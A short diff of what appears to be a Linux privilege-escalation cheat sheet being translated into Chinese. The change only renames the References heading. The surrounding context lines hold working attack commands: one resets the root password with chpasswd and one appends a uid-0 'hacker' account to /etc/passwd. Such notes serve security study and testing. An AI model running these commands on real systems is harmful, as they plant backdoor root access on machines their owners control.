@@ -129,7 +129,7 @@ echo "root:hacked" | chpasswd
 ```bash
 echo hacker:$((mkpasswd -m SHA-512 myhackerpass || openssl passwd -1 -salt mysalt myhackerpass || echo '$1$mysalt$7DTZJIc9s6z60L6aj0Sui.') 2>/dev/null):0:0::/:/bin/bash >> /etc/passwd
 ```
-## References
+## <span class="translation-source-anchor" id="references"></span>参考资料
 
 - [1] [Set 内置命令（Bash Reference Manual）](https://www.gnu.org/s/bash/manual/html_node/The-Set-Builtin.html)
 - [2] [setresuid(2) — Linux 手册页](https://man7.org/linux/man-pages/man2/setresuid.2.html)
